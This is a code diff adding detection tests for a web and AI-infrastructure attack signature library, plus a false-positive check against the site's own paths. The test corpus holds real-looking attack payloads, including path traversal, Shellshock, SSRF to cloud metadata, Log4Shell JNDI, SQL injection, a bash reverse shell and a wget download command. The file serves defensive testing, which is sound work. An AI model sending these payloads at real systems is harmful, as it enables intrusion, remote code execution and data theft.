@@ -338,3 +338,58 @@ def test_cloudflare_dns_signals(col):
     text = json.dumps(feed)
     assert "198.51.100.7" not in text and "2001:db8:1:2::9" not in text
     assert col.state["dns_since"] == "2026-12-05T14:00:25Z"
+
+
+# ------------------------------------------------------------------ library v2: detection corpus and false positives
+CORPUS = [
+    ("/v1/chat/completions", "AIX-001"), ("/api/tags", "AIX-002"), ("/mcp", "AIX-003"), ("/api/jobs/", "AIX-004"),
+    ("/ajax-api/2.0/mlflow/get-artifact?path=../../etc/passwd", "AIX-005"), ("/gradio_api/info", "AIX-006"),
+    ("/api/kernels", "AIX-007"), ("/api/v1/validate/code", "AIX-008"), ("/v2/models", "AIX-009"),
+    ("/.huggingface/token", "AIX-010"), ("/sdapi/v1/txt2img", "AIX-012"), ("/collections", "AIX-013"),
+    ("/api/v1/chatflows", "AIX-014"), ("/model.safetensors", "AIX-016"),
+    ("/remote/fgt_lang?lang=/../../../..//////////dev/cmdb/sslvpn_websession", "WEB-101"), ("/vpn/../vpns/cfg/smb.conf", "WEB-102"),
+    ("/dana-na/../dana/html5acc/guacamole/../../../../../../etc/passwd?/dana/html5acc/guacamole/", "WEB-103"),
+    ("/tmui/login.jsp/..;/tmui/locallb/workspace/fileRead.jsp", "WEB-104"), ("/pages/createpage-entervariables.action", "WEB-105"),
+    ("/autodiscover/autodiscover.json?@zdi/Powershell", "WEB-106"), ("/ssl-vpn/hipreport.esp", "WEB-107"),
+    ("/moveitisapi/moveitisapi.dll?action=m2", "WEB-108"), ("/cgi-bin/status?x=() { :; }; /bin/cat /etc/passwd", "WEB-109"),
+    ("/user/register?element_parents=account/mail/%23value", "WEB-111"),
+    ("/index.php?s=/Index/\\think\\app/invokefunction&function=call_user_func_array", "WEB-112"),
+    ("/GponForm/diag_Form?images/", "WEB-113"), ("/SDK/webLanguage", "WEB-114"), ("/_ignition/execute-solution", "WEB-115"),
+    ("/ui/vropspluginui/rest/services/uploadova", "WEB-116"), ("/api/index.php/v1/config/application?public=true", "WEB-117"),
+    ("/?url=http://169.254.169.254/latest/meta-data/iam/", "WEB-120"), ("/?q={{7*7}}", "WEB-122"),
+    ("/?user[$ne]=x", "WEB-124"), ("/?__proto__[admin]=1", "WEB-127"), ("/?cmd=bash -i >%26 /dev/tcp/10.0.0.1/4444 0>%261", "WEB-130"),
+    ("/shell?cd+/tmp;wget+http://1.2.3.4/x.sh;chmod+777+x.sh", "WEB-131"), ("/containers/json", "WEB-132"),
+    ("/api/v1/namespaces/default/secrets", "WEB-133"), ("/actuator/heapdump", "WEB-134"), ("/swagger-ui.html", "WEB-137"),
+    ("/.github/workflows/deploy.yml", "WEB-141"), ("/composer.lock", "WEB-142"), ("/.kube/config", "WEB-143"),
+    ("/id_rsa", "WEB-144"), ("/storage/logs/laravel.log", "WEB-145"), ("/adminer.php", "WEB-146"),
+    ("/uploads/shell.phtml", "WEB-147"), ("/../../proc/self/environ", "WEB-148"),
+    ("/.env", "WEB-008"), ("/?id=1 UNION SELECT password FROM users", "WEB-001"), ("/${jndi:ldap://x.example/a}", "WEB-006"),
+]
+
+
+@pytest.mark.parametrize("path,expected", CORPUS)
+def test_detection_corpus(col, path, expected):
+    col.web_access([access("203.0.113.9", path.replace(" ", "%20"), ua="Mozilla/5.0")])
+    got = [e["sig"] for e in col.new]
+    assert expected in got, f"{path} -> {got}"
+
+
+def test_shellshock_in_the_user_agent(col):
+    col.web_access([access("203.0.113.9", "/", 200, ua="() { :; }; echo; /bin/bash -c 'id'")])
+    assert col.new[0]["sig"] == "WEB-110"
+
+
+def test_no_false_positives_on_the_sites_own_paths(col):
+    """Every page, asset and API path the site really serves must match nothing in the library."""
+    site = ROOT / "site"
+    paths = ["/" + p.relative_to(site).as_posix() for p in site.rglob("*") if p.is_file()]
+    paths += ["/", "/api/chat", "/api/reset", "/api/products", "/api/quote", "/api/shoppers", "/api/checkout", "/api/whoami",
+              "/api/health", "/api/cipher/status", "/api/soc/feed?since=1796480000.5", "/api/soc/library",
+              "/assets/soc.js?v=20261205f", "/index.html?utm_source=linkedin&utm_medium=social", "/.well-known/security.txt"]
+    hits = []
+    for p in paths:
+        t = collect.decode(p)
+        for s in [s for s in L.WEB if s.on == "target"] + L.AI_INFRA:
+            if s.rx.search(t):
+                hits.append(f"{p} -> {s.id}")
+    assert not hits, "false positives:\n" + "\n".join(hits)
